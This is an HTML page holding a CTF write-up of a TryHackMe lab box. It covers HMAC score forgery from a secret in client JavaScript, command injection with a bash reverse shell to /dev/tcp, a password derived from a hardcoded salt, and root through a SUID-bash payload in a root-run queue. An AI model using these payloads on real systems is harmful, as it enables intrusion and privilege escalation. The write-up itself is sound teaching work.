@@ -1,0 +1,127 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8"/>
+<meta name="viewport" content="width=device-width,initial-scale=1"/>
+<meta name="theme-color" content="#030305"/>
+<title>TryHackMe Advent of Cyber Side Quest 1 - Write Up | pumkin</title>
+<meta name="description" content="TryHackMe Advent of Cyber Side Quest 1 write up: HMAC score forgery, command injection, deterministic credentials, and a root maintenance queue."/>
+<link rel="icon" href="../cat.png"/>
+<style>
+*,*::before,*::after{margin:0;padding:0;box-sizing:border-box}
+:root{--bg:#030305;--border:rgba(255,255,255,.06);--text:#fafafa;--muted:#9ca3af;--dim:#6b7280;--purple:#c084fc;--emerald:#34d399}
+body{background:var(--bg);color:var(--text);font-family:'Inter',system-ui,-apple-system,sans-serif;min-height:100vh;overflow-x:hidden;position:relative}body::before{content:'';position:fixed;inset:0;background:linear-gradient(rgba(255,255,255,.015) 1px,transparent 1px),linear-gradient(90deg,rgba(255,255,255,.015) 1px,transparent 1px);background-size:60px 60px;z-index:0;pointer-events:none}.cyber-grid{position:fixed;inset:0;z-index:0;pointer-events:none;overflow:hidden}.cyber-grid::before{content:'';position:absolute;width:100%;height:100%;background:radial-gradient(circle at 50% 0%,rgba(168,85,247,.08),transparent 50%)}
+main{position:relative;z-index:1;min-height:100vh;width:100%;padding:2rem .75rem}@media(min-width:768px){main{padding:3rem 1rem}}.max-w{max-width:72rem;width:100%;margin:0 auto}.nav-row{display:flex;align-items:center;gap:1rem;margin-bottom:2rem;flex-wrap:wrap}.back-btn{display:inline-flex;align-items:center;gap:.5rem;padding:.5rem 1rem;border-radius:.75rem;background:rgba(255,255,255,.03);border:1px solid var(--border);color:var(--muted);text-decoration:none;font-family:monospace;font-size:.75rem;text-transform:uppercase;letter-spacing:.1em}.back-btn:hover{color:#c084fc;border-color:rgba(168,85,247,.5)}.icon-sm{width:14px;height:14px}.panel{background:#0a0b0f;border:1px solid var(--border);border-radius:1rem;overflow:hidden}.writeup-body{padding:1.25rem;max-width:none;margin:0 auto}@media(min-width:768px){.writeup-body{padding:2rem}}.meta{color:var(--dim);font-size:.75rem;font-family:monospace;letter-spacing:.1em;text-transform:uppercase;margin-bottom:1rem}h1{font-size:1.75rem;font-weight:800;text-transform:uppercase;margin-bottom:1.5rem}@media(min-width:768px){h1{font-size:2.5rem}}h2{font-size:1.25rem;color:var(--purple);margin:2.5rem 0 1rem;padding-bottom:.5rem;border-bottom:1px solid var(--border)}p,li{color:var(--muted);font-size:.95rem;line-height:1.75}p{margin-bottom:1rem}ul,ol{margin:0 0 1rem 1.25rem}li{margin-bottom:.25rem}strong{color:var(--text)}a{color:var(--purple)}code{font-family:monospace;font-size:.85rem;background:rgba(168,85,247,.1);color:var(--purple);padding:2px 6px;border-radius:6px}pre{background:rgba(0,0,0,.5);border:1px solid var(--border);border-radius:.75rem;padding:1rem;margin:1rem 0;font:.8rem/1.6 monospace;color:var(--emerald);white-space:pre-wrap;overflow-wrap:anywhere}.info-grid{display:grid;grid-template-columns:1fr;gap:.75rem;margin:1rem 0}@media(min-width:768px){.info-grid{grid-template-columns:repeat(3,1fr)}}.info-cell{background:rgba(0,0,0,.3);border:1px solid var(--border);border-radius:.75rem;padding:1rem}.lbl{color:var(--dim);font:.65rem monospace;text-transform:uppercase;letter-spacing:.1em;margin-bottom:.25rem}.val{font-size:.9rem;font-weight:600}.tag{display:inline-block;padding:2px 10px;border-radius:9999px;font:.7rem monospace;letter-spacing:.1em;text-transform:uppercase}.tag-easy{background:rgba(52,211,153,.1);border:1px solid rgba(52,211,153,.3);color:var(--emerald)}.tag-linux{background:rgba(168,85,247,.1);border:1px solid rgba(168,85,247,.3);color:var(--purple)}.footer{text-align:center;padding-top:3rem;color:var(--dim);font:10px monospace;letter-spacing:.15em;text-transform:uppercase}
+</style>
+</head>
+<body><div class="cyber-grid"></div><main><div class="max-w">
+<div class="nav-row"><a href="../writeups.html" class="back-btn"><svg class="icon-sm" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="m12 19-7-7 7-7"/><path d="M19 12H5"/></svg>Write Ups</a><a href="../challenges.html" class="back-btn">Challenges</a><a href="../index.html" class="back-btn">Home</a></div>
+<div class="panel"><div class="writeup-body"><p class="meta">tryhackme / easy / linux</p><h1>TryHackMe Advent of Cyber Side Quest 1</h1>
+<div class="info-grid"><div class="info-cell"><div class="lbl">Platform</div><div class="val">TryHackMe</div></div><div class="info-cell"><div class="lbl">Difficulty</div><div class="val"><span class="tag tag-easy">Easy</span></div></div><div class="info-cell"><div class="lbl">OS</div><div class="val"><span class="tag tag-linux">Linux</span></div></div></div>
+
+<h2>Enumeration</h2><pre>PORT      STATE SERVICE VERSION
+22/tcp    open  ssh     OpenSSH 9.6p1 Ubuntu 3ubuntu13.5 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey:
+|   256 63:48:73:43:65:17:00:2b:e0:0f:47:ff:0c:b2:e8:a9 (ECDSA)
+|_  256 28:cb:64:ea:f9:22:74:91:1b:cd:4d:b9:3b:14:07:50 (ED25519)
+31337/tcp open  http    Werkzeug httpd 3.1.9 (Python 3.12.3)
+|_http-server-header: Werkzeug/3.1.9 Python 3.12.3
+|_http-title: Cypher Creek Ransom Portal
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel</pre>
+
+<h2>Score Forgery</h2><p>The webpage contains a game where we have to click the cards before the time runs out, getting one point per card clicked on time. The server receives the score through the <code>/api/score</code> endpoint:</p><pre>{"score":0,"sig":"fa06b55f46d580d41bd0076a7ee6c5809e9b71d1f91cd9a2b22ba1dc0ddbd49d"}</pre><p>The signature looks like a SHA256 hash. We try hashing some keywords to match the signature, but have no success.</p><p>The page source reveals <code>sha256.js</code> and <code>game.js</code>. In <code>game.js</code> we find:</p><pre>const SCORE_SECRET = "yeti-loves-round-numbers";</pre><p>The hashing function is in <code>sha256.js</code>:</p><pre>function hmacSha256Hex(keyStr, msgStr) {
+  const enc = new TextEncoder();
+  const digest = hmacSha256(enc.encode(keyStr), enc.encode(msgStr));
+  return bytesToHex(digest);
+}</pre><p>Call the function from the browser console:</p><pre>hmacSha256Hex("yeti-loves-round-numbers", "100")
+"ec8425c96f613570d7bdc5c513c6e579ee707a187adaf7826c33f237dbebccc9"</pre><p>Use the signature to forge the POST request by intercepting it in Burp Suite:</p><pre>{"score":100,"sig":"ec8425c96f613570d7bdc5c513c6e579ee707a187adaf7826c33f237dbebccc9"}</pre><p>This grants access to <code>/vault</code> and the first flag.</p>
+
+<h2>Command Injection</h2><p>The vault page contains <strong>File recovery</strong> functionality. Try some input to see what it returns:</p><pre>[recover] searching the Cypher Stream for 'asdf'...
+[recover] no bundle for 'asdf' in the stream.
+[recover] check the household name and try again.</pre><p>Use a quote to trigger an error:</p><pre>Command '/opt/cypher-stream/recover.sh asdf'' returned non-zero exit status 2.</pre><p>The input is not sanitized and runs inside a command line, so we can escape it and achieve command injection. Test with:</p><pre>asdf | id</pre><pre>uid=1001(relay) gid=1001(relay) groups=1001(relay)</pre><p>Craft a reverse shell and set up a listener:</p><pre>nc -lnvp 4010
+
+asdf | bash -c 'bash -i &gt;&amp; /dev/tcp/IP/4010 0&gt;&amp;1'</pre><p>We gain a shell as <code>relay</code> and get the user flag.</p>
+
+<h2>Privilege Escalation</h2><p>There are several scripts in <code>/opt/cypher-stream</code>:</p><pre>-rwxr-x--- 1 relay relay   40 Nov  5 12:07 flag_enum.txt
+-rwxr-x--- 1 relay relay  730 Sep 29 06:54 keygen.py
+drwxr-x--- 2 relay relay 4096 Sep 29 05:48 queue
+-rwxr-x--- 1 relay relay  876 Oct 26 18:13 recover.sh
+-rw-r--r-- 1 root  root  1087 Sep 29 06:54 relay-maintenance-runner.py</pre><p>The third flag is in <code>flag_enum.txt</code>.</p>
+
+<h2>Operator Credentials</h2><p>Inspect <code>keygen.py</code>:</p><pre>#!/usr/bin/env python3
+"""
+Cypher Stream relay. Operator key rotation utility.
+
+Internal tool. Regenerates the operator maintenance account's password
+whenever the relay is re-imaged, so we never ship the same password twice
+across deployments. Derives from the box's own hostname plus our fixed
+rotation salt. Deterministic, no state to lose, no secret to leak in
+a config file.
+
+Do not commit the salt anywhere public. (B.)
+"""
+import hashlib
+import socket
+
+ROTATION_SALT = "ransommit-cypher-2026"
+
+def operator_password() -&gt; str:
+    hostname = socket.gethostname()
+    digest = hashlib.sha256((hostname + ROTATION_SALT).encode()).hexdigest()
+    return digest[:16]
+
+if __name__ == "__main__":
+    print(operator_password())</pre><p>The script uses the hardcoded salt <code>ransommit-cypher-2026</code> and hashes it together with the hostname. Running the script gives the <code>operator</code> password:</p><pre>password: 88986b5ea2e6d9c5</pre><p>Run <code>su operator</code> and get the next flag in <code>/home/operator/operator.txt</code>.</p>
+
+<h2>Root Maintenance Queue</h2><p>The other script in the folder is <code>relay-maintenance-runner.py</code>:</p><pre>#!/usr/bin/env python3
+"""
+Relay maintenance runner.
+
+The operator account is not trusted with sudo. Anything operator needs
+done that requires root gets dropped in their maintenance directory
+instead and actioned on the next pass.
+"""
+import os
+import pwd
+import stat
+import subprocess
+import time
+
+TASKS_DIR = "/home/operator/maintenance"
+OPERATOR_UID = pwd.getpwnam("operator").pw_uid
+
+def process_once():
+    if not os.path.isdir(TASKS_DIR):
+        return
+    for name in os.listdir(TASKS_DIR):
+        path = os.path.join(TASKS_DIR, name)
+        try:
+            st = os.lstat(path)
+        except FileNotFoundError:
+            continue
+        if not stat.S_ISREG(st.st_mode):
+            continue
+        if st.st_uid != OPERATOR_UID:
+            continue
+        time.sleep(2)
+        try:
+            subprocess.run(["/bin/bash", path], timeout=10)
+        except Exception:
+            pass
+        try:
+            os.remove(path)
+        except FileNotFoundError:
+            pass
+
+if __name__ == "__main__":
+    while True:
+        process_once()
+        time.sleep(3)</pre><p>The script runs in the background and checks every three seconds. It is a root-run maintenance queue:</p><ol><li>Scans <code>/home/operator/maintenance</code>.</li><li>Selects regular files owned by <code>operator</code>.</li><li>Waits two seconds.</li><li>Runs each file as <code>/bin/bash /home/operator/maintenance/&lt;filename&gt;</code>.</li><li>Deletes it afterward.</li></ol><p>Create a payload script that creates a SUID Bash binary in <code>/tmp</code>:</p><pre>cat &gt; /home/operator/maintenance/task.sh &lt;&lt;'EOF'
+#!/bin/bash
+cp /bin/bash /tmp/rootbash
+chmod 4755 /tmp/rootbash
+EOF</pre><p>Wait two or three seconds and run:</p><pre>/tmp/rootbash -p
+rootbash-5.2# whoami
+root</pre><p>Do not forget the <code>-p</code> flag. It means privileged mode in Bash. Without it, Bash drops the elevated privileges and runs as <code>operator</code>.</p><p>Get the root flag.</p>
+</div></div><p class="footer">pumkin / write ups</p>
+</div></main></body></html>
